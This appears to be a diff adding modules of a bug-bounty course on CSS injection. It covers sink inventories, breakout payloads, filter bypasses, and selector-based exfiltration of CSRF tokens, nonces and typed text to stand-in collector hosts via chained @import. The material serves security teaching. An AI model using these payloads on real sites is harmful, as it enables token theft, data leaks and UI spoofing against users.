+    <details><summary>Check yourself: a filter blocks the literal text <code>url(</code>. Name three ways a request still fires.</summary><p>Escaped spellings (<code>u\72l(</code>); <code>image-set("//host/x" 1x)</code>, which takes a string with no <code>url(</code>; and <code>@import "//host/x";</code>. Also a <code>var()</code> fallback the filter never evaluates.</p></details>
+    <details><summary>Check yourself: would Roundcube's <code>strcasecmp($value,'fixed')</code> catch <code>f\69xed</code>?</summary><p>No: the raw string isn't "fixed". Whether the rest of the sanitizer lets <code>f\69xed</code> through is a separate question you'd test. The browser reads it as <code>fixed</code> either way.</p></details>
+  </div>
+</section>
+
+<!-- ============================================================ 10 -->
+<section class="mod" id="a3">
+  <span class="eyebrow">*:is([style], style, link[rel=stylesheet])</span>
+  <h2><span class="num">10</span>Finding injection points</h2>
+  <p class="goal">Most CSS injections are never found because nobody inventories the sinks. These 13 families produced the reports and CVEs in this course.</p>
+
+  <div class="tbl"><table>
+    <thead><tr><th>Sink family</th><th>Looks like</th><th>Real instances</th></tr></thead>
+    <tbody>
+      <tr><td>1. Input reflected into a <code>&lt;style&gt;</code> block</td><td><code>?color=</code>-style params, colour or theme values concatenated into CSS</td><td>ApostropheCMS CVE-2026-33889 (colour → <code>&lt;style&gt;</code>); Mermaid CVE-2022-31108 (<code>textColor</code> → <code>&lt;style&gt;</code>)</td></tr>
+      <tr><td>2. Param reflected into <code>style=""</code></td><td><code>?country=</code> → <code>background-image:url(/XX.svg)</code></td><td>dsonbacker ($250); Avito <a href="https://hackerone.com/reports/276747">#276747</a></td></tr>
+      <tr><td>3. Param that <b>builds a stylesheet URL</b></td><td><code>extcss=</code>, <code>theme=</code>, <code>skin=</code>, <code>color_scheme=</code>, <code>root=</code></td><td>Grammarly <a href="https://hackerone.com/reports/500436">#500436</a>; Uber <a href="https://hackerone.com/reports/125791">#125791</a> ($3,000 chain); Acronis <a href="https://hackerone.com/reports/1245165">#1245165</a>; Clario <a href="https://hackerone.com/reports/783993">#783993</a></td></tr>
+      <tr><td>4. Theme / colour / custom-CSS settings</td><td>sidebar themes, label colours, "custom CSS" boxes, signatures</td><td>Slack <a href="https://hackerone.com/reports/679969">#679969</a>; GitLab <a href="https://hackerone.com/reports/1665658">#1665658</a>; Snipe-IT CVE-2026-86738; ApostropheCMS CVE-2026-33889; MISP CVE-2026-112183</td></tr>
+      <tr><td>5. Markup languages</td><td>BBCode params, Markdown with HTML, image size/style directives</td><td>phpBB CVE-2019-16108; Discourse CVE-2022-46162; Rocket.Chat <a href="https://hackerone.com/reports/1401268">#1401268</a>; Mistune CVE-2026-44899; Grav CVE-2026-55890</td></tr>
+      <tr><td>6. Diagram renderers</td><td>Mermaid <code>themeCSS</code>, <code>fontFamily</code>, <code>classDef</code></td><td>GitLab <a href="https://gitlab.com/gitlab-org/gitlab/-/issues/337181">#337181</a>, <a href="https://gitlab.com/gitlab-org/gitlab/-/issues/347523">#347523</a>; Mermaid CVE-2022-31108, CVE-2026-41159, -41148, -50159</td></tr>
+      <tr><td>7. HTML sanitizers at defaults</td><td>DOMPurify with no <code>FORBID_TAGS</code> <b>keeps <code>&lt;style&gt;</code> and <code>style=</code></b></td><td>Voorivex (2 × $4,850); Rocket.Chat; Outlook (Heyes 2026)</td></tr>
+      <tr><td>8. Email HTML</td><td>webmail, helpdesk tickets, notification emails</td><td>Roundcube (8 CVEs 2024–26); Zimbra CVE-2025-66376 (CISA KEV); Fastmail (2 × $1,000); FreeScout CVE-2026-40497</td></tr>
+      <tr><td>9. Framework serializers</td><td>style objects escaped for HTML not CSS; values concatenated into selectors</td><td>Hono CVE-2026-44458; Astro CVE-2026-114127; Tuta GHSA-24v3-254g-jv85; Chartkick CVE-2020-16254</td></tr>
+      <tr><td>10. Class injection</td><td><code>customClass</code> from user data, reusing the app's own CSS</td><td>Rocket.Chat <a href="https://hackerone.com/reports/1379645">#1379645</a></td></tr>
+      <tr><td>11. SVG</td><td>SVG <code>&lt;style&gt;</code>, <code>&lt;animate attributeName=style&gt;</code>, uploaded SVG opened directly</td><td>Roundcube CVE-2026-48848; dom-sanitizer CVE-2026-40301</td></tr>
+      <tr><td>12. Server-side CSS processors</td><td>Less/Sass, HTML→PDF renderers</td><td>Kibana <a href="https://hackerone.com/reports/858874">#858874</a> (Less → JS, High); WeasyPrint CVE-2026-49452 (SSRF)</td></tr>
+      <tr><td>13. Client JS sinks</td><td><code>cssText</code>, <code>setAttribute('style'</code>, <code>insertRule(</code>, <code>link.href=…+'.css'</code></td><td>Grammarly and Acronis were both DOM sinks</td></tr>
+    </tbody>
+  </table></div>
+
+  <h3>The probe sequence</h3>
+  <ol>
+    <li><b>Canary.</b> Send an inert marker (<code>cssq7x</code>) everywhere. Find it in the raw response <em>and</em> the rendered DOM. Write down the exact context.</li>
+    <li><b>Benign visual test.</b> Add one harmless declaration that fits the context (<code>;outline:3px solid red</code>). Confirm it in <b>Computed</b>.</li>
+    <li><b>Request test.</b> Swap in <code>background:url(//YOUR-COLLECTOR/probe)</code>. A hit proves the fetch path and that CSP lets it out. No hit while the style applies means CSP blocked it (Module 17).</li>
+    <li><b>Matching vs non-matching.</b> If selectors are available, prove one conditional: right value fires, wrong value stays silent.</li>
+  </ol>
+
+  <div class="code"><span class="cap">grep -nE over downloaded JS bundles</span><pre>rel=["']?stylesheet|\.css["'`]\s*[+)]|createElement\(["']link
+cssText|setAttribute\(["']style|insertRule\(|adoptedStyleSheets|replaceSync\(
+(extcss|theme|skin|color_?scheme|custom_?css|stylesheet)\s*[=:]
+DOMPurify\.sanitize\(|FORBID_TAGS|dangerouslySetInnerHTML|v-html|\[innerHTML\]
+mermaid\.(initialize|init|run)|securityLevel|themeCSS|themeVariables</pre></div>
+
+  <div class="lab"><div class="hd">Your turn<span>30 min</span></div>
+    <ol>
+      <li>Pick a program you already hunt. Run the grep list over its JS bundles from your recon output. Save the hits to <code>css_sinks.txt</code>.</li>
+      <li>For each "builds a stylesheet URL" hit, write down which user value feeds it.</li>
+      <li>List every styling feature: themes, colour pickers, markdown, diagrams, email, signatures.</li>
+      <li>Copy the CSP header (and any <code>&lt;meta http-equiv&gt;</code> CSP) into your notes for Module 17.</li>
+    </ol>
+  </div>
+</section>
+
+<!-- ============================================================ 11 -->
+<section class="mod" id="a4">
+  <span class="eyebrow">x;} *{ /* you are out */ } y{</span>
+  <h2><span class="num">11</span>Breaking out &amp; filter bypass</h2>
+  <p class="goal">Know the exit for each context. Then learn to spot the gap between how a filter reads CSS and how the browser reads it, using one real bug worked in full.</p>
+
+  <h3>Anatomy of a breakout</h3>
+  <figure class="fig"><div class="sv">
+  <svg viewBox="0 0 800 232" role="img" aria-label="The site template wraps the input in url(...).svg; the attacker input closes url, adds declarations and a request, then opens a comment that swallows the site's leftover .svg)">
+    <text class="m sans" x="10" y="50">site builds</text>
+    <text class="m sans" x="10" y="110">your input</text>
+    <text class="m sans" x="10" y="176">browser reads</text>
+    <rect class="gr" x="100" y="30" width="210" height="32" rx="4"/><text class="t" x="205" y="51" text-anchor="middle">background-image:url(/flags/</text>
+    <rect class="bx dash" x="316" y="30" width="80" height="32" rx="4"/><text class="m" x="356" y="51" text-anchor="middle">INPUT</text>
+    <rect class="gr" x="402" y="30" width="60" height="32" rx="4"/><text class="t" x="432" y="51" text-anchor="middle">.svg)</text>
+    <rect class="atk" x="100" y="90" width="390" height="32" rx="4"/><text class="rt" x="295" y="111" text-anchor="middle">x);width:100vw;height:100vh;background:url(//c/i);/*</text>
+    <rect class="gr" x="100" y="156" width="208" height="32" rx="4"/><text class="t" x="204" y="177" text-anchor="middle">background-image:url(/flags/</text>
+    <rect class="atk" x="314" y="156" width="30" height="32" rx="4"/><text class="rt" x="329" y="177" text-anchor="middle">x)</text>
+    <rect class="atk" x="350" y="156" width="196" height="32" rx="4"/><text class="rt" x="448" y="177" text-anchor="middle">;width:100vw;height:100vh;</text>
+    <rect class="atk" x="552" y="156" width="166" height="32" rx="4"/><text class="rt" x="635" y="177" text-anchor="middle">background:url(//c/i);</text>
+    <rect class="atk" x="724" y="156" width="24" height="32" rx="4"/><text class="rt" x="736" y="177" text-anchor="middle">/*</text>
+    <rect class="gr dash" x="752" y="156" width="44" height="32" rx="4"/><text class="m" x="774" y="177" text-anchor="middle">.svg)</text>
+    <line class="lnl" x1="329" y1="188" x2="329" y2="198"/><text class="m sans s11" x="329" y="212" text-anchor="middle">closes url(</text>
+    <line class="lnl" x1="448" y1="188" x2="448" y2="198"/><text class="m sans s11" x="448" y="212" text-anchor="middle">new declarations</text>
+    <line class="lnl" x1="635" y1="188" x2="635" y2="198"/><text class="m sans s11" x="635" y="212" text-anchor="middle">your request</text>
+    <line class="lnl" x1="760" y1="188" x2="760" y2="198"/><text class="m sans s11" x="796" y="212" text-anchor="end">comment eats</text><text class="m sans s11" x="796" y="226" text-anchor="end">leftovers</text>
+  </svg></div>
+  <figcaption><b>A real $250 breakout</b> (<a href="https://medium.com/@dsonbacker/a-250-css-injection-my-first-finding-on-hackerone-8863ad253560">dsonbacker</a>). Every breakout has the same three moves: <b>close</b> what the site opened, <b>add</b> your own CSS, and <b>neutralize</b> what the site appends afterwards.</figcaption></figure>
+
+  <h3>Context → breakout</h3>
+  <div class="tbl"><table>
+    <thead><tr><th>You land in</th><th>Sink shape</th><th>Breakout</th><th>Watch for</th></tr></thead>
+    <tbody>
+      <tr><td>Value inside a <code>&lt;style&gt;</code> rule</td><td><code>body{background:#IN}</code></td><td><code>red} *{…} x{</code></td><td>The trailing <code>x{</code> soaks up the site's leftover <code>}</code></td></tr>
+      <tr><td>Unquoted <code>url()</code></td><td><code>url(/img/IN.png)</code></td><td><code>x);background:url(//c/);/*</code></td><td>The trailing comment eats <code>.png)</code></td></tr>
+      <tr><td>Quoted string in <code>&lt;style&gt;</code></td><td><code>content:"IN"</code></td><td><code>"} *{…} x{"</code></td><td><code>\22</code> doesn't close a string (it's a literal quote); you need a real <code>"</code></td></tr>
+      <tr><td>Quoted string in a <code>style</code> <b>attribute</b></td><td><code>style='font-family:"IN"'</code></td><td><code>&amp;quot;;…</code> may work</td><td>The HTML parser decodes entities first (Module 06 drawing)</td></tr>
+      <tr><td>Selector position</td><td><code>.theme-IN{…}</code></td><td><code>x{} *{…} y</code></td><td>Mermaid-style scoping: <code>}</code>, <code>:not(&amp;)</code>, <code>~</code>, <code>+</code></td></tr>
+      <tr><td><code>style=""</code> value</td><td><code>style="color:IN"</code></td><td><code>red;position:fixed;inset:0</code></td><td>If <code>"</code> survives, it's HTML attribute injection, a better bug</td></tr>
+      <tr><td><code>&lt;style&gt;</code> block, <code>&lt;</code> not encoded</td><td>anywhere in the block</td><td><code>&lt;/style&gt;&lt;img src=x&gt;</code></td><td>Now it's HTML injection → possible XSS (ApostropheCMS CVE-2026-33889)</td></tr>
+      <tr><td>Colour field</td><td><code>#IN</code></td><td>try <code>--</code>, <code>;</code>, <code>}</code>, <code>"</code></td><td>Apostrophe: a value starting <code>--</code> skipped validation</td></tr>
+    </tbody>
+  </table></div>
+
+  <h3>Worked example: Roundcube <code>position: fixed !important</code></h3>
+  <p>Webmail renders strangers' emails, so Roundcube stops email CSS from using <code>position:fixed</code> (which could cover the whole UI, Module 04). The check was <code>strcasecmp($value, 'fixed') === 0</code>. That PHP function compares two strings ignoring case and returns 0 only if they are <b>identical</b>.</p>
+
+  <figure class="fig"><div class="sv">
+  <svg viewBox="0 0 800 290" role="img" aria-label="The value fixed !important fails an exact-match check, is split into two allowed words, passes unchanged, and the browser reads it as position fixed which covers the interface">
+    <defs>
+      <marker id="m8" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#3A3F47"/></marker>
+      <marker id="m8g" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#9AA0A8"/></marker>
+      <marker id="m8r" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#B03A2E"/></marker>
+    </defs>
+    <text class="m sans s11 b" x="10" y="18">SANITIZER: reads the value as a string</text>
+    <rect class="atk" x="10" y="30" width="150" height="48" rx="4"/>
+    <text class="rt" x="85" y="50" text-anchor="middle">position:</text><text class="rt" x="85" y="68" text-anchor="middle">fixed !important</text>
+    <line class="ln" x1="160" y1="54" x2="188" y2="54" marker-end="url(#m8)"/>
+    <rect class="bx" x="190" y="30" width="180" height="48" rx="4"/>
+    <text class="t" x="280" y="50" text-anchor="middle">strcasecmp(value,</text><text class="t" x="280" y="68" text-anchor="middle">'fixed') === 0 ?</text>
+    <line class="lnl dash" x1="280" y1="78" x2="280" y2="108" marker-end="url(#m8g)"/>
+    <text class="m sans s11" x="288" y="97">yes</text>
+    <rect class="gr dash" x="190" y="110" width="180" height="34" rx="4"/><text class="m sans" x="280" y="131" text-anchor="middle">rewrite to absolute</text>
+    <text class="m sans s11" x="280" y="160" text-anchor="middle">(path not taken)</text>
+    <line class="atkline" x1="370" y1="54" x2="398" y2="54" marker-end="url(#m8r)"/>
+    <text class="rt sans s11 b" x="384" y="44" text-anchor="middle">no</text>
+    <rect class="bx" x="400" y="30" width="170" height="48" rx="4"/>
+    <text class="t sans" x="485" y="50" text-anchor="middle">split on spaces</text><text class="t" x="485" y="68" text-anchor="middle">['fixed','!important']</text>
+    <line class="ln" x1="570" y1="54" x2="598" y2="54" marker-end="url(#m8)"/>
+    <rect class="bx" x="600" y="30" width="190" height="48" rx="4"/>
+    <text class="t sans" x="695" y="50" text-anchor="middle">each word allowed?</text><text class="t" x="695" y="68" text-anchor="middle">fixed ✓  !important ✓</text>
+    <line class="ln" x1="695" y1="78" x2="695" y2="118" marker-end="url(#m8)"/>
+    <rect class="atk" x="600" y="120" width="190" height="48" rx="4"/>
+    <text class="rt sans" x="695" y="140" text-anchor="middle">output, unchanged:</text><text class="rt" x="695" y="158" text-anchor="middle">position:fixed !important</text>
+    <line class="lnl dash" x1="10" y1="196" x2="790" y2="196"/>
+    <text class="m sans s11 b" x="10" y="214">BROWSER: reads the value as CSS</text>
+    <line class="ln" x1="695" y1="168" x2="695" y2="226" marker-end="url(#m8)"/>
+    <rect class="bx" x="600" y="228" width="190" height="48" rx="4"/>
+    <text class="t sans" x="695" y="248" text-anchor="middle">value = fixed</text><text class="m sans s11" x="695" y="266" text-anchor="middle">+ priority flag</text>
+    <line class="atkline" x1="600" y1="252" x2="454" y2="252" marker-end="url(#m8r)"/>
+    <rect class="atk" x="190" y="228" width="262" height="48" rx="4"/>
+    <text class="rt sans b" x="321" y="248" text-anchor="middle">pinned to the window</text><text class="rt sans s11" x="321" y="266" text-anchor="middle">covers the Roundcube interface</text>
+  </svg></div>
+  <figcaption><b>Nextcloud/Roundcube <a href="https://hackerone.com/reports/3590586">#3590586</a>, Medium 5.4.</b> The exact-match check fails, so the special "rewrite fixed" rule never runs. The generic check then inspects each word on its own, and each word is legal. The browser treats <code>!important</code> as a priority flag and applies <code>fixed</code>, so the email draws a fake sign-in screen over the interface. No bounty was paid because that asset wasn't reward-eligible.</figcaption></figure>
+
+  <div class="rule"><p><b>The general lesson.</b> Every filter bypass in this module is a gap between <em>how the filter reads CSS</em> (as a string) and <em>how the browser reads it</em> (decoded, tokenized, with priorities). When you see regexes, <code>str_replace</code>, exact-match checks or "blocked words" near CSS, the table below is your test plan.</p></div>
+
+  <h3>Filter-bypass catalogue (each one shipped as a real bug)</h3>
+  <div class="tbl"><table>
+    <thead><tr><th>Bypass</th><th>Shape</th><th>Where it worked</th></tr></thead>
+    <tbody>
+      <tr><td>Hex-escaped keywords</td><td><code>u\72l(</code>, <code>\000075rl(</code></td><td>Roundcube CVE-2026-114728</td></tr>
+      <tr><td><code>!important</code> / spacing vs exact-match</td><td><code>position: fixed !important</code></td><td>Roundcube <a href="https://hackerone.com/reports/3590586">#3590586</a></td></tr>
+      <tr><td>Alternative request sinks</td><td><code>image-set("//h/x" 1x)</code>, <code>@import "x";</code>, <code>cursor</code>, <code>list-style-image</code>, <code>mask-image</code>, <code>content</code>, <code>filter:url(x.svg#f)</code>, <code>@font-face</code></td><td>Heyes 2026; Gmail <code>image-set(var(--x,'//host'))</code></td></tr>
+      <tr><td><code>var()</code> fallback</td><td><code>background-image:var(--x, url(//h/1.gif))</code></td><td>Roundcube CVE-2026-48846</td></tr>
+      <tr><td>Check one copy, render another</td><td>filter runs on a stripped copy; the original is emitted</td><td>Roundcube CVE-2024-42010</td></tr>
+      <tr><td>Stripping re-joins leftovers</td><td>removing a fragment glues the rest into new markup</td><td>Zimbra CVE-2025-66376 → stored XSS, CISA KEV</td></tr>
+      <tr><td>Legacy presentational attributes</td><td><code>&lt;body background=…&gt;</code>, <code>bgcolor=</code> copied unquoted into <code>url()</code></td><td>Roundcube <a href="https://hackerone.com/reports/3590583">#3590583</a>; WeasyPrint CVE-2026-49452</td></tr>
+      <tr><td>SVG animation writes CSS later</td><td><code>&lt;animate attributeName="style"&gt;</code></td><td>Roundcube CVE-2026-48848, CVE-2026-35545</td></tr>
+      <tr><td>CSSOM re-serialization mutation</td><td>escaped <code>@keyframes</code>/<code>@media</code> names decode to <code>}*{…}</code> when read back</td><td>Fastmail (2 × $1,000, Heyes 2026); Google CTF 2024</td></tr>
+      <tr><td>Scope-prefix escape</td><td><code>:not(&amp;)</code>, unmatched <code>}</code>, escaped selector chars, <code>~</code>/<code>+</code></td><td>Mermaid CVE-2026-41159, -50159; GitLab #337181, #347523</td></tr>
+      <tr><td>Prefix-only / unanchored regex</td><td><code>^\d+</code> accepts <code>100;background:url(…)</code></td><td>Mistune CVE-2026-44899; Chartkick; tarteaucitron</td></tr>
+      <tr><td>Regex-replace allowlist</td><td>only <code>prop: value</code> spans inspected, so <code>@import</code> passes</td><td>html_sanitize_ex CVE-2026-68747</td></tr>
+      <tr><td>Parser-differential URLs</td><td><code>url(/\5c/host/x)</code> looks relative, resolves cross-host</td><td>Fastmail proxy bypass (Heyes 2026)</td></tr>
+    </tbody>
+  </table></div>
+  <p>Two engine quirks from the same research: Firefox ignores a <code>}</code> before a property name inside <code>style=""</code>, and missing closing parentheses are tolerated at end of input.</p>
+
+  <div class="lab"><div class="hd">Your turn<span>45 min</span></div>
+    <ol>
+      <li>In <code>play.html</code>, reproduce the dsonbacker breakout: wrap your input in <code>style="background-image:url(/flags/INPUT.svg)"</code> by hand and confirm in Computed that your declarations apply.</li>
+      <li>Rewrite your request four ways: <code>url(</code>, <code>u\72l(</code>, <code>\75 rl(</code>, <code>image-set("…" 1x)</code>. Confirm each one hits your <code>http.server</code> log.</li>
+      <li>Write <code>u/**/rl(</code> and confirm it does <b>not</b> fire.</li>
+      <li>Write the naive regex a developer might use to block <code>url(</code>, then list three rows of the table that beat it.</li>
+    </ol>
+  </div>
+</section>
+
+<!-- ============================================================ 12 -->
+<section class="mod" id="a5">
+  <span class="eyebrow">input[name=csrf][value^="9"] ~ * { background: url(//c/9) }</span>
+  <h2><span class="num">12</span>Exfil I: stealing attributes</h2>
+  <p class="goal">The core technique behind most paid CSS reports: a selector tests an attribute, and a match triggers a request that names the guess.</p>
+
+  <h3>The three conditions (Gualtieri, 2018)</h3>
+  <ol>
+    <li>The data is in an <b>attribute</b> when CSS evaluates.</li>
+    <li>You can write a <b>selector</b> that reaches it, which needs a <code>&lt;style&gt;</code> or a stylesheet, not <code>style=""</code>.</li>
+    <li>A property that <b>fetches a URL</b> applies to a <b>drawn</b> element.</li>
+  </ol>
+
+  <h3>One round, step by step</h3>
+  <pre class="mermaid">%%{init: {"theme":"neutral"}}%%
+sequenceDiagram
+  participant P as Target site
+  participant V as Victim's browser
+  participant A as Your server
+  P->>V: page with your CSS and input value="9f3a1c"
+  Note over V: checks every rule<br/>[value^="0"]? no ... [value^="9"]? yes
+  V->>A: GET /leak?p=9
+  Note over A: first character = 9
+  A-->>V: round 2 rules: [value^="90"] ... [value^="9f"]
+  V->>A: GET /leak?p=9f
+  Note over A: repeat until the token is complete</pre>
+  <p>You write one rule per possible next character (16 for a hex token, about 62 for letters and digits). Exactly one matches, and its URL tells you the character. How round 2 reaches the browser (a reload, or a held-open <code>@import</code>) is Module 13.</p>
+
+  <div class="code"><span class="cap">skeleton: one round, one rule per candidate</span><pre><span class="c">/* hidden input: fetch on a drawn sibling or ancestor */</span>
+input[name=csrf][value^="9"] ~ *      { background:url(//c.example/p?9) }
+html:has(input[name=csrf][value^="a"]) { --a:url(//c.example/p?a) }
+<span class="c">/* several matches on one element overwrite each other, so layer them (Module 05) */</span>
+html { background: var(--a,none), var(--b,none), var(--c,none) }</pre></div>
+
+  <h3>The hidden-input problem</h3>
+  <figure class="fig"><div class="sv">
+  <svg viewBox="0 0 780 210" role="img" aria-label="The hidden input cannot fire a request because it is not drawn; the root element via has and a later sibling via the tilde combinator are drawn and fire the request instead">
+    <defs><marker id="m12" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#B03A2E"/></marker></defs>
+    <line class="ln" x1="95" y1="50" x2="95" y2="80"/>
+    <line class="ln" x1="95" y1="110" x2="95" y2="150"/>
+    <line class="ln" x1="95" y1="110" x2="255" y2="150"/>
+    <rect class="bx" x="40" y="20" width="110" height="30" rx="4"/><text class="t b" x="95" y="40" text-anchor="middle">html</text>
+    <rect class="bx" x="40" y="80" width="110" height="30" rx="4"/><text class="t" x="95" y="100" text-anchor="middle">form</text>
+    <rect class="bx dash" x="20" y="150" width="150" height="30" rx="4"/><text class="t" x="95" y="170" text-anchor="middle">input (hidden)</text>
+    <rect class="bx" x="200" y="150" width="110" height="30" rx="4"/><text class="t" x="255" y="170" text-anchor="middle">button</text>
+    <text class="m sans s11" x="95" y="198" text-anchor="middle">not drawn → no request</text>
+    <rect class="atk" x="620" y="70" width="150" height="50" rx="4"/>
+    <text class="rt sans b" x="695" y="92" text-anchor="middle">your server</text><text class="rt s11" x="695" y="110" text-anchor="middle">GET /leak?p=9</text>
+    <line class="atkline" x1="150" y1="35" x2="618" y2="82" marker-end="url(#m12)"/>
+    <text class="rt sans s11" x="384" y="46" text-anchor="middle">html:has(…): the root is drawn → request</text>
+    <line class="atkline" x1="310" y1="165" x2="618" y2="108" marker-end="url(#m12)"/>
+    <text class="rt sans s11" x="470" y="156" text-anchor="middle">~ sibling is drawn → request</text>
+  </svg></div>
+  <figcaption><b>Make something drawn fire the request.</b> Tested in Chromium 154, Chrome 152 and Firefox 157: the hidden input's own background never loads, while the <code>~</code> sibling and the <code>html:has()</code> root both do. <code>:has()</code> ships in Chrome 105+, Firefox 121+ and Safari 15.4+.</figcaption></figure>
+
+  <h3>Typed text: attribute vs property</h3>
+  <figure class="fig"><div class="sv">
+  <svg viewBox="0 0 780 210" role="img" aria-label="Typing changes the input's live value property, but CSS selectors read only the value attribute, so typed text is invisible to CSS unless React copies it back into the attribute">
+    <defs>
+      <marker id="m15" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#3A3F47"/></marker>
+      <marker id="m15g" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#9AA0A8"/></marker>
+      <marker id="m15r" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#B03A2E"/></marker>
+    </defs>
+    <rect class="bx" x="250" y="60" width="280" height="130" rx="6"/>
+    <text class="t sans b" x="390" y="80" text-anchor="middle">one &lt;input&gt; element</text>
+    <rect class="bg" x="268" y="94" width="244" height="30" rx="4"/><text class="t" x="390" y="114" text-anchor="middle">attribute: value=""</text>
+    <rect class="bg" x="268" y="144" width="244" height="30" rx="4"/><text class="t" x="390" y="164" text-anchor="middle">property: .value="hunter2"</text>
+    <rect class="gr" x="20" y="144" width="160" height="30" rx="4"/><text class="t sans" x="100" y="164" text-anchor="middle">user types</text>
+    <line class="ln" x1="180" y1="159" x2="266" y2="159" marker-end="url(#m15)"/>
+    <text class="m sans s11" x="223" y="150" text-anchor="middle">changes</text>
+    <rect class="atk" x="600" y="20" width="170" height="30" rx="4"/><text class="rt" x="685" y="40" text-anchor="middle">[value^="h"]</text>
+    <line class="atkline" x1="640" y1="50" x2="472" y2="92" marker-end="url(#m15r)"/>
+    <text class="rt sans s11" x="650" y="70">reads only this</text>
+    <path class="lnl dash" d="M512,159 C566,159 566,112 514,110" marker-end="url(#m15g)"/>
+    <text class="m sans s11" x="572" y="140">React copies it back</text>
+  </svg></div>
+  <figcaption><b>Why the classic "CSS keylogger" is mostly dead.</b> Typing updates the live <em>property</em>; selectors read the <em>attribute</em>, which stays as the page sent it. React controlled inputs still copy the value back into the attribute (React 19.3.1 source, issue #11896 still open), so the keylogger works on React apps. Vue and Angular don't copy it back.</figcaption></figure>
+
+  <h3>Status in 2026</h3>
+  <div class="tbl"><table>
+    <thead><tr><th>Technique</th><th>Status</th><th>Basis</th></tr></thead>
+    <tbody>
+      <tr><td><code>^=</code> / <code>$=</code> / <code>*=</code> on server-rendered attributes</td><td><span class="chip works">works</span></td><td>tested Chromium 154, Chrome 152, Firefox 157</td></tr>
+      <tr><td>Hidden input via <code>~</code> or <code>:has()</code></td><td><span class="chip works">works</span></td><td>same</td></tr>
+      <tr><td><code>[value$=a]</code> keylogger, plain inputs</td><td><span class="chip dead">dead</span></td><td>property ≠ attribute (PortSwigger 2026 + lab)</td></tr>
+      <tr><td>Keylogger on React controlled inputs</td><td><span class="chip works">works</span></td><td>React source; not every input type audited <span class="chip unv">unverified</span></td></tr>
+      <tr><td><code>:checked</code> state (checkbox, radio, option)</td><td><span class="chip works">works</span></td><td>live state; basis of the 2026 <code>&lt;select&gt;</code> keylogger</td></tr>
+      <tr><td>CSP <code>nonce</code>, header CSP</td><td><span class="chip dead">hidden</span></td><td>HTML spec hides the attribute, SVG and MathML too in tested builds</td></tr>
+      <tr><td>Nonce, meta-only CSP, or copied into another attribute</td><td><span class="chip works">works</span></td><td>hiding needs a header policy; Rails <code>csp_meta_tag</code> copies it (rails#51580)</td></tr>
+    </tbody>
+  </table></div>
+
+  <h3>What's worth stealing: inventory the DOM first</h3>
+  <div class="tbl"><table>
+    <thead><tr><th>Target</th><th>Selector shape</th><th>Seen in</th></tr></thead>
+    <tbody>
+      <tr><td><code>&lt;meta name=csrf-token content&gt;</code></td><td><code>html:has(meta[name=csrf-token][content^="a"])</code></td><td>GitLab #347523</td></tr>
+      <tr><td>Hidden form tokens</td><td><code>input[name=_token]</code>, <code>authenticity_token</code>, <code>csrfmiddlewaretoken</code></td><td>FreeScout CVE-2026-40497; Snipe-IT CVE-2026-86738</td></tr>
+      <tr><td><code>data-*</code> identity</td><td><code>[data-test-name^="j"]</code></td><td>Acronis #1245165</td></tr>
+      <tr><td>Token in <code>&lt;script src&gt;</code></td><td><code>html:has(script[src*="token=ab"])</code></td><td>Voorivex (2 × $4,850)</td></tr>
+      <tr><td>Token in <code>href</code> / <code>action</code> / <code>src</code></td><td><code>a[href*="code=x"]</code></td><td>blind-css-exfiltration targets</td></tr>
+      <tr><td>Prefilled <code>value=""</code></td><td><code>input[name=email][value^="a"]</code></td><td>every framework</td></tr>
+      <tr><td>Existence (1 bit)</td><td><code>html:has(.admin-panel)</code></td><td>role oracle</td></tr>
+    </tbody>
+  </table></div>
+  <p>Acronis said it plainly: the same injection on a page without personal data was rated lower. Check the injected page <em>and every page that loads the same stylesheet</em>.</p>
+
+  <div class="lab"><div class="hd">Your turn<span>60 min</span></div>
+    <ol>
+      <li>In <code>play.html</code>, write 16 rules (<code>0</code>–<code>9</code>, <code>a</code>–<code>f</code>) for the first character of the csrf value, each with its own URL <code>/p-X</code>. Reload and read your server log: one hit.</li>
+      <li>Write round 2 by hand for the next character using what you learned. That's the manual version of what Module 13 automates.</li>
+      <li>Put two matching rules on the same element, watch one leak vanish, then fix it with variables.</li>
+      <li>In the KB lab (Module 22), prove a match/non-match pair under the <code>allow</code> mode.</li>
+    </ol>
+  </div>
+</section>
+
+<!-- ============================================================ 13 -->
+<section class="mod" id="a6">
+  <span class="eyebrow">@import url(//c/next1); /* held open */</span>
+  <h2><span class="num">13</span>Exfil II: whole tokens in one visit</h2>
+  <p class="goal">One round leaks one character, and a CSRF token has 32 or more. Here are the four ways to get the rest without sending the victim 32 links.</p>
+
+  <h3>Method A: re-load per character</h3>
+  <p>Frame or reload the page, sending each load the next round's rules. It needs a frameable page or repeated visits, so it's the least practical against <code>X-Frame-Options</code> or SameSite cookies.</p>
+
+  <h3>Method B: chained <code>@import</code> (Pepe Vila 2018–19; d0nut's <a href="https://github.com/d0nutptr/sic">sic</a>)</h3>
+  <pre class="mermaid">%%{init: {"theme":"neutral"}}%%
+sequenceDiagram
+  participant B as Victim's browser
+  participant S as Your server
+  B->>S: GET /start (your @import)
+  S-->>B: round-1 rules + @import /next1
+  B->>S: GET /next1
+  Note over S: holds /next1 open (no answer yet)
+  B->>S: GET /leak?p=9 (a round-1 rule matched)
+  S-->>B: now answers /next1: round-2 rules + @import /next2
+  B->>S: GET /next2 (held open)
+  B->>S: GET /leak?p=9f
+  S-->>B: answers /next2 ... and so on
+  Note over B,S: one page view, whole token</pre>
+  <p>The browser applies a sheet while a nested import is still pending and re-checks rules when it arrives. Your server simply waits to answer each import until it knows the previous character.</p>
+  <ul>
+    <li><b>Needs:</b> control of the <em>start</em> of a <code>&lt;style&gt;</code>, <code>style-src</code> allowing your host, and a server that keeps state.</li>
